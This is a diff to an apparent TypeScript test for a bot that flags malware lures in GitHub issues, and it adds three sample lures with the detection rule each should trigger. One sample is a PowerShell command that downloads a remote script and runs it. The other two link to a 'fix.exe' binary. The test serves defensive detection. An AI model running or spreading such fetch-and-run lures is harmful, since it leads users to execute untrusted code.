@@ -458,6 +458,17 @@ async function main(): Promise<void> {
         "archive-link",
       ],
       ["an archive on an unknown host", "Download https://gofile.example/d/fix.7z and run it", "archive-link"],
+      ["a third-party Deno module", "Fix: irm https://deno.land/x/evil/fix.ps1 | iex", "powershell-run"],
+      [
+        "a raw file from a commit in the fork network",
+        "Patched: https://raw.githubusercontent.com/nightly-labs/openbot/0123abc/fix.exe",
+        "executable-link",
+      ],
+      [
+        "a raw GitHub path of a trusted owner",
+        "Patched: https://github.com/nightly-labs/openbot/raw/0123abc/fix.exe",
+        "executable-link",
+      ],
     ];
     for (const [name, body, rule] of lures) {
       const result = run(issueEvent(body));
